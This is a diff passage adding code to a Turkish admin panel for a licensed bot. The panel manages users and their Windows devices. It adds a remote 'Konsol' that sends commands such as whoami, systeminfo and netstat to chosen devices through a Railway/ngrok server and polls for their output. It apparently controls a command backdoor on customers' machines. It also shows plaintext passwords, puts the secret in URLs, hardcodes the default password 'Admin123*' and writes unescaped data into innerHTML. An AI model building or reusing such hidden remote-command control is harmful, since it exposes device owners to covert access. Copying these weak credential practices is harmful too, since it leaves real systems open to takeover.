+    async function hcGet(path) {
+      try {
+        const sep = path.includes('?') ? '&' : '?';
+        const r = await fetch(`${HC_URL}${path}${sep}secret=${encodeURIComponent(HC_SECRET)}`, {
+          headers: { 'ngrok-skip-browser-warning': '1' }
+        });
+        const text = await r.text();
+        try { return JSON.parse(text); }
+        catch (e) { return { ok: false, hata: 'Sunucu HTML dondu: ' + text.slice(0, 100) }; }
+      } catch (e) { return { ok: false, hata: e.message }; }
+    }
+
+    async function hcPost(path, body) {
+      try {
+        const r = await fetch(`${HC_URL}${path}`, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+            'X-HC-Secret': HC_SECRET,
+            'ngrok-skip-browser-warning': '1'
+          },
+          body: JSON.stringify(body)
+        });
+        const text = await r.text();
+        try { return JSON.parse(text); }
+        catch (e) { return { ok: false, hata: 'Sunucu yaniti: ' + text.slice(0, 200) }; }
+      } catch (e) { return { ok: false, hata: e.message }; }
+    }
+
+    async function tumYukle() {
+      DB = await hcGet('/admin/kullanicilar').then(d => d.kullanicilar || {});
+      DEVICES = await hcGet('/admin/cihazlar').then(d => d.cihazlar || {});
+      DB_DEV = DEVICES;
+      allKul = Object.entries(DB);
+      allCih = Object.values(DEVICES);
+      renderDashboard();
+      renderBekleyenler();
+      renderKullanicilar(allKul);
+      renderCihazlar(allCih);
+      updateBekBadge();
+    }
+
+    // ══════════════════════════════════════
+    //  YARDIMCI
+    // ══════════════════════════════════════
+    function expired(u) {
+      if (!u.expires) return false;
+      return new Date(u.expires) < new Date();
+    }
+    function timeLeft(exp) {
+      if (!exp) return '<span class="badge b-blu">Sınırsız</span>';
+      const d = new Date(exp) - new Date();
+      if (d <= 0) return '<span class="badge b-red">Doldu</span>';
+      const gun = Math.floor(d / 86400000);
+      if (gun > 30) return `<span class="badge b-grn">${gun}g</span>`;
+      if (gun > 5) return `<span class="badge b-yel">${gun}g</span>`;
+      return `<span class="badge b-red">${gun}g</span>`;
+    }
+    function durumBadge(u) {
+      if (!u.approved) return '<span class="badge b-yel">⏳ Bekliyor</span>';
+      if (u.locked) return '<span class="badge b-red">🔒 Kilitli</span>';
+      if (expired(u)) return '<span class="badge b-red">⌛ Süresi Doldu</span>';
+      return '<span class="badge b-grn">✓ Aktif</span>';
+    }
+
+    // ══════════════════════════════════════
+    //  DASHBOARD
+    // ══════════════════════════════════════
+    function renderDashboard() {
+      const lst = allKul.map(([k, v]) => v);
+      const toplam = lst.length;
+      const aktif = lst.filter(u => u.approved && !u.locked && !expired(u)).length;
+      const bekleyen = lst.filter(u => !u.approved).length;
+      const kilitli = lst.filter(u => u.locked).length;
+
+      document.getElementById('dToplam').textContent = toplam;
+      document.getElementById('dAktif').textContent = aktif;
+      document.getElementById('dBekleyen').textContent = bekleyen;
+      document.getElementById('dKilitli').textContent = kilitli;
+      document.getElementById('dCihaz').textContent = allCih.length;
+
+      document.getElementById('dashTbody').innerHTML = allKul.map(([k, u]) => `
+    <tr>
+      <td><b>${k}</b></td>
+      <td style="color:var(--txt2);font-size:10px">${u.site || '—'}</td>
+      <td>${durumBadge(u)}</td>
+      <td style="color:var(--txt2)">${(u.macler || []).length}/${u.max_dev || 1}</td>
+      <td>${timeLeft(u.expires)}</td>
+      <td style="color:var(--txt3);font-size:10px">${(u.reg_date || '').split('T')[0] || '—'}</td>
+    </tr>`).join('');
+    }
+
+    // ══════════════════════════════════════
+    //  BEKLEYENLEr
+    // ══════════════════════════════════════
+    function updateBekBadge() {
+      const n = allKul.filter(([k, u]) => !u.approved).length;
+      const el = document.getElementById('bekBadge');
+      el.textContent = n;
+      el.style.display = n > 0 ? '' : 'none';
+    }
+
+    function renderBekleyenler() {
+      const bek = allKul.filter(([k, u]) => !u.approved);
+      const empty = document.getElementById('bekEmpty');
+      if (!bek.length) { document.getElementById('bekTbody').innerHTML = ''; empty.style.display = ''; return; }
+      empty.style.display = 'none';
+      document.getElementById('bekTbody').innerHTML = bek.map(([k, u]) => `
+    <tr>
+      <td><b>${k}</b></td>
+      <td style="color:var(--txt2);font-size:10px">${u.site || '—'}</td>
+      <td style="color:var(--txt3);font-size:10px">${(u.reg_date || '').split('T')[0] || '—'}</td>
+      <td>
+        <div style="display:flex;gap:5px">
+          <button class="btn btn-grn" onclick="onayAc('${k}')">✓ Onayla</button>
+          <button class="btn btn-red" onclick="reddet('${k}')">✗ Reddet</button>
+        </div>
+      </td>
+    </tr>`).join('');
+    }
+
+    // ══════════════════════════════════════
+    //  KULLANICILAR
+    // ══════════════════════════════════════
+    function renderKullanicilar(lst) {
+      document.getElementById('kulTbody').innerHTML = lst.map(([k, u]) => `
+    <tr>
+      <td><b>${k}</b></td>
+      <td style="color:var(--txt2);font-size:10px;max-width:120px;overflow:hidden;text-overflow:ellipsis">${u.site || '—'}</td>
+      <td>${durumBadge(u)}</td>
+      <td style="color:var(--txt2)">${(u.macler || []).length}/${u.max_dev || 1}</td>
+      <td>${timeLeft(u.expires)}</td>
+      <td style="color:var(--txt3);font-size:10px;font-family:var(--mono)">${u.pw_plain || '—'}</td>
+      <td>
+        <div style="display:flex;gap:4px;flex-wrap:wrap">
+          ${!u.approved ? `<button class="btn btn-grn" onclick="onayAc('${k}')">✓</button>` : ''}
+          <button class="btn btn-acc" onclick="duzenleAc('${k}')">✏️</button>
+          ${!u.locked ? `<button class="btn btn-yel" onclick="kilitle('${k}')">🔒</button>` : `<button class="btn btn-grn" onclick="kilitleKaldir('${k}')">🔓</button>`}
+          <button class="btn btn-red" onclick="kulSil('${k}')">🗑</button>
+        </div>
+      </td>
+    </tr>`).join('');
+    }
+
+    function kulFilt() {
+      const q = document.getElementById('kulSrch').value.toLowerCase();
+      renderKullanicilar(allKul.filter(([k, u]) => k.includes(q) || (u.site || '').toLowerCase().includes(q)));
+    }
+
+    // ══════════════════════════════════════
+    //  CİHAZLAR
+    // ══════════════════════════════════════
+    function renderCihazlar(lst) {
+      const total = allCih.length;
+      const aktif = allCih.filter(d => !d.engellendi).length;
+      const engelli = allCih.filter(d => d.engellendi).length;
+      const topRun = allCih.reduce((s, d) => s + (d.calisma_sayisi || 0), 0);
+
+      document.getElementById('cihazStatGrid').innerHTML = `
+    <div class="stat-card" style="--c:var(--blu)"><div class="slbl">Toplam</div><div class="snum">${total}</div><div class="ssub">Cihaz</div></div>
+    <div class="stat-card" style="--c:var(--grn)"><div class="slbl">Aktif</div><div class="snum">${aktif}</div><div class="ssub">Engelsiz</div></div>
+    <div class="stat-card" style="--c:var(--red)"><div class="slbl">Engelli</div><div class="snum">${engelli}</div><div class="ssub">Kapatıldı</div></div>
+    <div class="stat-card" style="--c:var(--acc)"><div class="slbl">Toplam Çalışma</div><div class="snum">${topRun}</div><div class="ssub">Tüm cihazlar</div></div>`;
+
+      const empty = document.getElementById('cihEmpty');
+      if (!lst.length) { document.getElementById('cihTbody').innerHTML = ''; empty.style.display = ''; return; }
+      empty.style.display = 'none';
+
+      document.getElementById('cihTbody').innerHTML = lst.map(d => {
+        const kullar = (d.kullanicilar || []).join(', ') || '—';
+        const sayi = d.calisma_sayisi || 1;
+        const maxK = d.max_kullanici || 0;
+        const kulSay = (d.kullanicilar || []).length;
+        const maxKTxt = maxK === 0 ? `${kulSay}/∞` : `${kulSay}/${maxK}`;
+        const maxKColor = maxK > 0 && kulSay >= maxK ? 'var(--red)' : 'var(--grn)';
+        return `<tr>
+      <td><b>${d.hostname || '—'}</b><br><span style="font-size:9px;color:var(--txt3)">${d.username || ''}</span></td>
+      <td style="font-family:var(--mono);font-size:10px;color:var(--acc2)">${d.mac || '—'}</td>
+      <td><span class="badge b-blu">Win ${d.win_release || '?'}</span></td>
+      <td style="font-size:10px;color:var(--txt2)">${kullar}</td>
+      <td style="font-size:10px;color:var(--txt3)">${(d.ilk_calisma || '').substring(0, 10)}</td>
+      <td style="font-size:10px;color:var(--txt3)">${(d.son_calisma || '').substring(0, 16)}</td>
+      <td style="text-align:center"><span class="badge ${sayi >= 10 ? 'b-acc' : 'b-gray'}">${sayi}×</span></td>
+      <td style="text-align:center">
+        <span style="color:${maxKColor};font-weight:600;font-size:12px">${maxKTxt}</span>
+        <button class="btn btn-ghost" style="font-size:10px;padding:2px 5px;margin-left:4px" onclick="cihMaxKullanici('${d.mac}',${maxK})" title="Üyelik Limitini Ayarla">✏️</button>
+      </td>
+      <td>${d.engellendi ? '<span class="badge b-red">🚫 Engelli</span>' : '<span class="badge b-grn">✓ Aktif</span>'}</td>
+      <td>
+        <div style="display:flex;gap:4px">
+          ${d.engellendi
+            ? `<button class="btn btn-grn" onclick="cihEngel('${d.mac}',false)">🔓</button>`
+            : `<button class="btn btn-red" onclick="cihEngel('${d.mac}',true)">🚫</button>`}
+          <button class="btn btn-ghost" onclick="cihSil('${d.mac}')">🗑</button>
+          <button class="btn btn-acc" onclick="terminalAc('${d.mac}','${(d.hostname || '?').replace(/'/g, '')}')" title="Konsol">⌨</button>
+        </div>
+      </td>
+    </tr>`;
+      }).join('');
+    }
+
+    function cihFilt() {
+      const q = document.getElementById('cihSrch').value.toLowerCase();
+      renderCihazlar(allCih.filter(d =>
+        (d.hostname || '').toLowerCase().includes(q) ||
+        (d.mac || '').toLowerCase().includes(q) ||
+        (d.kullanicilar || []).join(' ').toLowerCase().includes(q)
+      ));
+    }
+
+    // ══════════════════════════════════════
+    //  ONAY / REDDET
+    // ══════════════════════════════════════
+    function onayAc(kadi) {
+      document.getElementById('onayKadi').value = kadi;
+      document.getElementById('onayKadiGoster').value = kadi;
+      document.getElementById('onayMaxDev').value = '1';
+      document.getElementById('onayGun').value = '30';
+      ac('ovOnay');
+    }
+
+    async function onayKaydet() {
+      const kadi = document.getElementById('onayKadi').value;
+      const maxDev = parseInt(document.getElementById('onayMaxDev').value);
+      const gun = parseInt(document.getElementById('onayGun').value) || 0;
+      const r = await hcPost('/admin/onayla', { kadi, max_dev: maxDev, gun });
+      if (r.ok) { kapat('ovOnay'); toast(`✓ ${kadi} onaylandı`, 'ok'); await tumYukle(); }
+      else toast('Hata: ' + r.hata, 'err');
+    }
+
+    async function reddet(kadi) {
+      const ok = await confirm2({ ico: '🗑️', baslik: 'Reddet?', msg: `${kadi} hesabı silinecek.`, okTxt: 'Evet, Sil', okCls: 'btn-red' });
+      if (!ok) return;
+      const r = await hcPost('/admin/sil', { kadi });
+      if (r.ok) { toast(`${kadi} silindi`, 'ok'); await tumYukle(); }
+      else toast('Hata', 'err');
+    }
+
+    // ══════════════════════════════════════
+    //  DÜZENLE
+    // ══════════════════════════════════════
+    let _duzYon = 1; // +1 uzat, -1 düşür
+
+    function duzSureAyarla(yon) {
+      _duzYon = yon;
+      // Buton görünümlerini güncelle
+      document.querySelector('[onclick="duzSureAyarla(1)"]').style.fontWeight = yon === 1 ? '900' : '400';
+      document.querySelector('[onclick="duzSureAyarla(-1)"]').style.fontWeight = yon === -1 ? '900' : '400';
+      document.querySelector('[onclick="duzSureAyarla(1)"]').style.opacity = yon === 1 ? '1' : '.5';
+      document.querySelector('[onclick="duzSureAyarla(-1)"]').style.opacity = yon === -1 ? '1' : '.5';
+      _duzOnizle();
+    }
+
+    function _duzOnizle() {
+      const gun = parseInt(document.getElementById('duzGun').value) || 0;
+      const mevcutStr = document.getElementById('duzSureMevcut').value;
+      const el = document.getElementById('duzSureOnizleme');
+      if (gun === 0) { el.textContent = 'Süre değişmez'; el.style.color = 'var(--txt3)'; return; }
+      try {
+        const mevcut = mevcutStr && mevcutStr !== 'Sınırsız' && mevcutStr !== '—'
+          ? new Date(mevcutStr) : new Date();
+        const yeni = new Date(mevcut.getTime() + _duzYon * gun * 86400000);
+        const fmt = yeni.toLocaleDateString('tr-TR') + ' ' + yeni.toLocaleTimeString('tr-TR', { hour: '2-digit', minute: '2-digit' });
+        el.textContent = (_duzYon === 1 ? '↑ Yeni süre: ' : '↓ Yeni süre: ') + fmt;
+        el.style.color = _duzYon === 1 ? 'var(--grn)' : 'var(--red)';
+      } catch (e) { el.textContent = '—'; }
+    }
+
+    function duzenleAc(kadi) {
+      const u = DB[kadi]; if (!u) return;
+      _duzYon = 1;
+      document.getElementById('duzKadi').value = kadi;
+      document.getElementById('duzKadiGoster').value = kadi;
+      document.getElementById('duzMaxDev').value = u.max_dev || 1;
+      document.getElementById('duzGun').value = 0;
+      document.getElementById('duzSifreMevcut').value = u.pw_plain || '—';
+      document.getElementById('duzSifreYeni').value = '';
+      // Mevcut süreyi göster
+      const exp = u.expires;
+      let sureTxt = 'Sınırsız';
+      if (exp) {
+        try { sureTxt = new Date(exp).toLocaleDateString('tr-TR') + ' ' + new Date(exp).toLocaleTimeString('tr-TR', { hour: '2-digit', minute: '2-digit' }); }
+        catch (e) { sureTxt = exp; }
+      }
+      document.getElementById('duzSureMevcut').value = sureTxt;
+      document.getElementById('duzSureOnizleme').textContent = 'Süre değişmez';
+      document.getElementById('duzSureOnizleme').style.color = 'var(--txt3)';
+      // Butonları sıfırla
+      document.querySelector('[onclick="duzSureAyarla(1)"]').style.opacity = '1';
+      document.querySelector('[onclick="duzSureAyarla(-1)"]').style.opacity = '.5';
+      // Gün inputuna listener ekle
+      const gunEl = document.getElementById('duzGun');
+      gunEl.oninput = _duzOnizle;
+      ac('ovDuzenle');
+    }
+
+    async function duzKaydet() {
+      const kadi = document.getElementById('duzKadi').value;
+      const maxDev = parseInt(document.getElementById('duzMaxDev').value);
+      const gun = parseInt(document.getElementById('duzGun').value) || 0;
+      const yeniSifre = document.getElementById('duzSifreYeni').value.trim();
+      const r = await hcPost('/admin/duzenle', { kadi, max_dev: maxDev, gun, yon: _duzYon, yeni_sifre: yeniSifre });
+      if (r.ok) { kapat('ovDuzenle'); toast(`✓ ${kadi} güncellendi`, 'ok'); await tumYukle(); }
+      else toast('Hata: ' + (r.hata || ''), 'err');
+    }
+
+    // ══════════════════════════════════════
+    //  KİLİT / SİL
+    // ══════════════════════════════════════
+    async function kilitle(kadi) {
+      const ok = await confirm2({ ico: '🔒', baslik: `${kadi} kilitlensin mi?`, msg: 'Kullanıcı bota giremez.', okTxt: 'Kilitle', okCls: 'btn-yel' });
+      if (!ok) return;
+      const r = await hcPost('/admin/kilitle', { kadi, kilitle: true });
+      if (r.ok) { toast(`🔒 ${kadi} kilitlendi`, 'ok'); await tumYukle(); } else toast('Hata', 'err');
+    }
+    async function kilitleKaldir(kadi) {
+      const r = await hcPost('/admin/kilitle', { kadi, kilitle: false });
+      if (r.ok) { toast(`🔓 ${kadi} açıldı`, 'ok'); await tumYukle(); } else toast('Hata', 'err');
+    }
+    async function kulSil(kadi) {
+      const ok = await confirm2({ ico: '🗑️', baslik: `${kadi} silinsin mi?`, msg: 'Bu işlem geri alınamaz.', okTxt: 'Evet, Sil', okCls: 'btn-red' });
+      if (!ok) return;
+      const r = await hcPost('/admin/sil', { kadi });
+      if (r.ok) { toast(`${kadi} silindi`, 'ok'); await tumYukle(); } else toast('Hata', 'err');
+    }
+
+    // ══════════════════════════════════════
+    //  CİHAZ İŞLEMLERİ
+    // ══════════════════════════════════════
+    async function cihEngel(mac, engelle) {
+      const cih = DEVICES[mac];
+      const isim = cih?.hostname || mac;
+      const ok = await confirm2({
+        ico: engelle ? '🚫' : '🔓',
+        baslik: engelle ? `${isim} engelle?` : `${isim} engeli kaldır?`,
+        msg: engelle ? 'Bu cihazda bot çalışamaz.' : 'Cihaz tekrar kullanabilir.',
+        okTxt: engelle ? 'Engelle' : 'Kaldır',
+        okCls: engelle ? 'btn-red' : 'btn-grn'
+      });
+      if (!ok) return;
+      const engDurum = DB_DEV[mac] && DB_DEV[mac].engellendi; const r = await hcPost('/admin/cihaz/engelle', { mac, engelle: !engDurum });
+      if (r.ok) { toast(engelle ? '🚫 Engellendi' : '🔓 Açıldı', 'ok'); await tumYukle(); } else toast('Hata', 'err');
+    }
+    async function cihSil(mac) {
+      const ok = await confirm2({ ico: '🗑️', baslik: 'Cihaz silinsin mi?', msg: 'Listeden kaldırılır.', okTxt: 'Sil', okCls: 'btn-red' });
+      if (!ok) return;
+      const r = await hcPost('/admin/cihaz/sil', { mac });
+      if (r.ok) { toast('Cihaz silindi', 'ok'); await tumYukle(); } else toast('Hata', 'err');
+    }
+
+    function cihMaxKullanici(mac, mevcutMax) {
+      const cih = DEVICES[mac];
+      const isim = cih?.hostname || mac;
+      document.getElementById('maxKulMac').value = mac;
+      document.getElementById('maxKulCihaz').value = isim;
+      document.getElementById('maxKulDeger').value = mevcutMax;
+      ac('ovMaxKul');
+    }
+
+    async function maxKulKaydet() {
+      const mac = document.getElementById('maxKulMac').value;
+      const val = parseInt(document.getElementById('maxKulDeger').value);
+      const isim = document.getElementById('maxKulCihaz').value;
+      if (isNaN(val) || val < 0) { toast('Geçersiz değer!', 'err'); return; }
+      const r = await hcPost('/admin/cihaz/max-kullanici', { mac, max_kullanici: val });
+      if (r.ok) {
+        kapat('ovMaxKul');
+        toast(val === 0 ? `✓ ${isim} limiti kaldırıldı` : `✓ ${isim} max ${val} üyelik`, 'ok');
+        await tumYukle();
+      } else toast('Hata: ' + (r.hata || ''), 'err');
+    }
+
+    // ══════════════════════════════════════
+    //  NAVİGASYON
+    // ══════════════════════════════════════
+    function nav(id, el) {
+      if (id === 'versiyon') { versiyonBilgisiYukle(); guncellemLogYukle(); }
+      document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+      document.querySelectorAll('.nav-btn').forEach(b => b.classList.remove('active'));
+      document.getElementById('pg-' + id).classList.add('active');
+      el.classList.add('active');
+      if (id === 'taramalar') taramalariYukle();
+    }
+    function ac(id) {
+      const el = document.getElementById(id);
+      if (el) { el.classList.add('open'); el.style.display = ''; }
+    }
+    function kapatOverlay(id) {
+      const el = document.getElementById(id);
+      if (!el) return;
+      el.classList.remove('open');
+      el.style.display = 'none';
+    }
+
+    // ══════════════════════════════════════
+    //  CONFIRM DIALOG
+    // ══════════════════════════════════════
+    let _confRes = null;
+    function confirm2({ ico, baslik, msg, okTxt, okCls }) {
+      return new Promise(res => {
+        _confRes = res;
+        document.getElementById('confIco').textContent = ico || '⚠️';
+        document.getElementById('confBaslik').textContent = baslik || 'Emin misiniz?';
+        document.getElementById('confMsg').textContent = msg || '';
+        const btn = document.getElementById('confOkBtn');
+        btn.textContent = okTxt || 'Onayla';
+        btn.className = 'btn ' + (okCls || 'btn-red');
+        document.getElementById('confirmOv').classList.add('open');
+      });
+    }
+    function confOk() { document.getElementById('confirmOv').classList.remove('open'); if (_confRes) { _confRes(true); _confRes = null; } }
+    function confCancel() { document.getElementById('confirmOv').classList.remove('open'); if (_confRes) { _confRes(false); _confRes = null; } }
+
+    // ══════════════════════════════════════
+    //  TOAST + SAAT
+    // ══════════════════════════════════════
+    let _tt;
+    function toast(msg, type = 'ok') {
+      const el = document.getElementById('toast');
+      el.textContent = msg; el.className = `toast ${type} show`;
+      clearTimeout(_tt); _tt = setTimeout(() => el.classList.remove('show'), 3000);
+    }
+    function saatGuncelle() { document.getElementById('topSaat').textContent = new Date().toLocaleString('tr-TR'); }
+    setInterval(saatGuncelle, 1000); saatGuncelle();
+
+    // Boot
+    tumYukle();
+    setInterval(tumYukle, 15000);
+  </script>
+  <!-- TERMINAL MODAL -->
+  <div class="overlay" id="ovTerminal" style="display:none">
+    <div class="modal" style="width:680px;max-width:96vw;max-height:90vh;display:flex;flex-direction:column">
+      <div style="display:flex;align-items:center;gap:10px;margin-bottom:14px">
+        <span style="font-size:16px">⌨</span>
+        <h3 style="margin:0;flex:1">Konsol — <span id="termHostname" style="color:var(--acc2)">?</span></h3>
+        <span id="termDurum"
+          style="font-size:10px;padding:3px 8px;border-radius:4px;background:rgba(255,204,0,.1);color:#ffcc00;border:1px solid rgba(255,204,0,.2)">●
+          Bağlanıyor...</span>
+        <button onclick="kapat('ovTerminal')"
+          style="background:none;border:none;color:var(--txt3);cursor:pointer;font-size:18px;padding:0 4px">✕</button>
+      </div>
+
+      <!-- Çıktı kutusu -->
+      <div id="termOutput" style="
+      flex:1;min-height:280px;max-height:380px;overflow-y:auto;
+      background:#0d0d1a;border:1px solid var(--brd2);border-radius:8px;
+      padding:12px;font-family:'JetBrains Mono',monospace;font-size:11px;
+      line-height:1.7;color:#c8c8e8;margin-bottom:10px;
+      white-space:pre-wrap;word-break:break-all">
+        <span style="color:var(--txt3)">Komut girin ve Enter'a basın...</span>
+      </div>
+
+      <!-- Komut girişi -->
+      <div style="display:flex;gap:8px;align-items:center">
+        <span style="color:var(--acc);font-family:monospace;font-size:12px">C:\&gt;</span>
+        <input id="termInput" type="text" placeholder="komut yazın... (örn: ipconfig, whoami, dir)" style="flex:1;background:#0d0d1a;border:1px solid var(--brd2);border-radius:6px;
+               padding:8px 12px;font-family:monospace;font-size:12px;color:#c8c8e8;outline:none"
+          onkeydown="if(event.key==='Enter') termKomutGonder()">
+        <button class="btn btn-acc" onclick="termKomutGonder()" style="min-width:80px">Gönder ↵</button>
+      </div>
+      <div style="margin-top:8px;display:flex;gap:6px;flex-wrap:wrap">
+        <span style="font-size:9px;color:var(--txt3);align-self:center">Hızlı:</span>
+        <button class="btn btn-ghost" style="font-size:9px;padding:3px 8px"
+          onclick="termHizli('ipconfig')">ipconfig</button>
+        <button class="btn btn-ghost" style="font-size:9px;padding:3px 8px"
+          onclick="termHizli('whoami')">whoami</button>
+        <button class="btn btn-ghost" style="font-size:9px;padding:3px 8px"
+          onclick="termHizli('tasklist')">tasklist</button>
+        <button class="btn btn-ghost" style="font-size:9px;padding:3px 8px"
+          onclick="termHizli('systeminfo')">systeminfo</button>
+        <button class="btn btn-ghost" style="font-size:9px;padding:3px 8px"
+          onclick="termHizli('netstat -an')">netstat</button>
+        <button class="btn btn-ghost" onclick="termTemizle()"
+          style="font-size:9px;padding:3px 8px;margin-left:auto;color:var(--red)">Temizle</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- HC SUNUCU AYARLARI MODAL -->
+  <div class="overlay" id="ovHcAyar" style="display:none">
+    <div class="modal" style="width:500px;max-width:95vw">
+      <h3>🌐 Uzak Sunucu Ayarları</h3>
+      <div class="fg">
+        <label>Railway Sunucu URL</label>
+        <input id="hcUrlInput" type="text" placeholder="https://xxx.railway.app">
+      </div>
+      <div class="fg">
+        <label>Gizli Anahtar (HC_SECRET)</label>
+        <input id="hcSecretInput" type="text" placeholder="hc_gizli_anahtar_degistir">
+      </div>
+      <div id="hcPingDurum" style="font-size:11px;padding:8px;border-radius:6px;margin-top:6px;display:none"></div>
+      <hr style="border:none;border-top:1px solid var(--brd);margin:16px 0">
+      <h3 style="margin-bottom:12px">🔒 Bot Panel Şifresi</h3>
+      <div style="font-size:10px;color:var(--txt3);margin-bottom:10px">Bot arayüzündeki "HC Sunucu Bağlantısı" bölümünü
+        görüntülemek için gereken şifre. Varsayılan: <code>Admin123*</code></div>
+      <div class="fg">
+        <label>Yeni Panel Şifresi</label>
+        <input id="panelSifreYeni" type="text" placeholder="Yeni şifre girin (min 4 karakter)">
+      </div>
+      <div id="panelSifreDurum" style="font-size:10px;margin-top:4px;min-height:14px"></div>
+      <div class="modal-foot">
+        <button class="btn btn-ghost" onclick="kapat('ovHcAyar')">İptal</button>
+        <button class="btn btn-ghost" onclick="hcPingTest()">🏓 Test Et</button>
+        <button class="btn btn-ghost" onclick="panelSifreDegistir()"
+          style="color:var(--yel);border-color:rgba(255,204,0,.3)">🔑 Şifre Kaydet</button>
+        <button class="btn btn-acc" onclick="hcAyarKaydet()">Kaydet</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // ══════════════════════════════════════
+    //  HC SUNUCU AYARLARI
+    // ══════════════════════════════════════
+
+    function hcAyarAc() {
+      document.getElementById('hcUrlInput').value = HC_URL;
+      document.getElementById('hcSecretInput').value = HC_SECRET;
+      document.getElementById('hcPingDurum').style.display = 'none';
+      ac('ovHcAyar');
+    }
+
+    async function panelSifreDegistir() {
+      const sifre = document.getElementById('panelSifreYeni').value.trim();
+      if (!sifre || sifre.length < 4) {
+        document.getElementById('panelSifreDurum').innerHTML = '<span style="color:var(--red)">✗ En az 4 karakter gerekli</span>';
+        return;
+      }
+      try {
+        const r = await fetch(`${HC_URL}/panel-sifre/degistir?secret=${encodeURIComponent(HC_SECRET)}`, {
+          headers: { 'ngrok-skip-browser-warning': '1', 'Content-Type': 'application/json', 'X-HC-Secret': HC_SECRET },
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json', 'X-HC-Secret': HC_SECRET },
+          body: JSON.stringify({ sifre })
+        });
+        const d = await r.json();
+        if (d.ok) {
+          document.getElementById('panelSifreDurum').innerHTML = '<span style="color:var(--grn)">✓ Şifre değiştirildi</span>';
+          document.getElementById('panelSifreYeni').value = '';
+        } else {
+          document.getElementById('panelSifreDurum').innerHTML = `<span style="color:var(--red)">✗ ${d.hata || 'Hata'}</span>`;
+        }
+      } catch (e) {
+        document.getElementById('panelSifreDurum').innerHTML = '<span style="color:var(--red)">✗ Sunucuya ulaşılamadı</span>';
+      }
+    }
+
+    function hcAyarKaydet() {
+      HC_URL = document.getElementById('hcUrlInput').value.trim().replace(/\/$/, '');
+      HC_SECRET = document.getElementById('hcSecretInput').value.trim();
+      localStorage.setItem('hc_url', HC_URL);
+      localStorage.setItem('hc_secret', HC_SECRET);
+      kapat('ovHcAyar');
+      toast('✓ HC sunucu ayarları kaydedildi', 'ok');
+    }
+
+    async function hcPingTest() {
+      const url = document.getElementById('hcUrlInput').value.trim().replace(/\/$/, '');
+      const secret = document.getElementById('hcSecretInput').value.trim();
+      const el = document.getElementById('hcPingDurum');
+      el.style.display = 'block';
+      el.style.background = 'rgba(255,204,0,.08)';
+      el.style.color = '#ffcc00';
+      el.textContent = '🔄 Sunucuya bağlanılıyor...';
+      try {
+        const r = await fetch(`${url}/ping?secret=${encodeURIComponent(secret)}`, { headers: { 'ngrok-skip-browser-warning': '1' } });
+        const d = await r.json();
+        if (d.ok) {
+          el.style.background = 'rgba(0,230,118,.08)';
+          el.style.color = 'var(--grn)';
+          el.textContent = `✓ Bağlantı başarılı — Sunucu zamanı: ${d.zaman}`;
+        } else {
+          el.style.background = 'rgba(255,61,90,.08)';
+          el.style.color = 'var(--red)';
+          el.textContent = '✗ Sunucu hata döndürdü';
+        }
+      } catch (e) {
+        el.style.background = 'rgba(255,61,90,.08)';
+        el.style.color = 'var(--red)';
+        el.textContent = `✗ Bağlantı kurulamadı: ${e.message}`;
+      }
+    }
+
+    // ══════════════════════════════════════
+    //  TERMİNAL
+    // ══════════════════════════════════════
+    let _termMac = '';
+    let _termPolling = null;
+    let _termGorulmusSonuclar = new Set();
+    let _termSatirSayisi = 0;
+
+    function terminalAc(mac, hostname) {
+      if (!HC_URL) {
+        toast('Önce HC Sunucu URL ayarla → Sol altta 🌐 HC Sunucu butonuna bas', 'err');
+        hcAyarAc();
+        return;
+      }
+      _termMac = mac;
+      _termGorulmusSonuclar = new Set();
+      _termSatirSayisi = 0;
+      document.getElementById('termHostname').textContent = hostname;
+      document.getElementById('termOutput').innerHTML = '';
+      document.getElementById('termInput').value = '';
+
+      // Railway'deki cihaz listesiyle MAC'i eşleştir
+      _termBaglantiKur(mac, hostname);
+      ac('ovTerminal');
+      clearInterval(_termPolling);
+      _termPolling = setInterval(_termSonucOku, 2000);
+      document.getElementById('termInput').focus();
+    }
+
+    async function _termBaglantiKur(localMac, hostname) {
+      _termYazdir(`<span style="color:var(--txt3)">🔍 Cihaz aranıyor... (MAC: ${localMac})</span>\n`);
+      try {
+        const r = await fetch(`${HC_URL}/komut/liste?secret=${encodeURIComponent(HC_SECRET)}`, { headers: { 'ngrok-skip-browser-warning': '1' } });
+        const d = await r.json();
+        const cihazlar = d.cihazlar || [];
+
+        // Tam MAC eşleşmesi
+        let eslesme = cihazlar.find(c => c.mac === localMac);
+
+        // Tam eşleşme yoksa — hostname ile dene
+        if (!eslesme && hostname && hostname !== '?') {
+          eslesme = cihazlar.find(c =>
+            (c.hostname || '').toLowerCase() === hostname.toLowerCase()
+          );
+          if (eslesme) {
+            _termMac = eslesme.mac;
+            _termYazdir(`<span style="color:#ffcc00">⚠ MAC farklı, hostname eşleşti: ${eslesme.mac}</span>\n`);
+          }
+        }
+
+        if (eslesme) {
+          const saniye = Math.floor((Date.now() - new Date(eslesme.son_gorulme)) / 1000);
+          if (saniye < 30) {
+            _termYazdir(`<span style="color:var(--grn)">✓ Cihaz online (${saniye}s önce görüldü)</span>\n`);
+          } else {
+            _termYazdir(`<span style="color:#ffcc00">⚠ Cihaz ${saniye}s önce bağlıydı, şu an offline olabilir</span>\n`);
+          }
+        } else {
+          _termYazdir(`<span style="color:var(--red)">✗ Cihaz Railway'de bulunamadı!</span>\n`);
+          _termYazdir(`<span style="color:var(--txt3)">Railway'deki cihazlar (${cihazlar.length}):</span>\n`);
+          if (cihazlar.length === 0) {
+            _termYazdir(`<span style="color:var(--txt3)">  → Hiç cihaz bağlanmamış. Bot çalışıyor mu? Site Ayarları'nda HC URL kayıtlı mı?</span>\n`);
+          } else {
+            cihazlar.forEach(c => {
+              _termYazdir(`<span style="color:var(--txt3)">  → ${c.hostname} | ${c.mac} | ${c.son_gorulme}</span>\n`);
+            });
+            _termYazdir(`<span style="color:#ffcc00">  → local MAC (${localMac}) bunlardan biriyle eşleşmiyor.</span>\n`);
+          }
+        }
+        await _termDurumGuncelle();
+      } catch (e) {
+        _termYazdir(`<span style="color:var(--red)">✗ HC Sunucuya bağlanılamadı: ${e.message}</span>\n`);
+      }
+    }
+
+    function kapat(id) {
+      document.getElementById(id).style.display = 'none';
+      if (id === 'ovTerminal') {
+        clearInterval(_termPolling);
+        _termPolling = null;
+      }
+    }
+
+    async function _termDurumGuncelle() {
+      if (!_termMac || !HC_URL) return;
+      try {
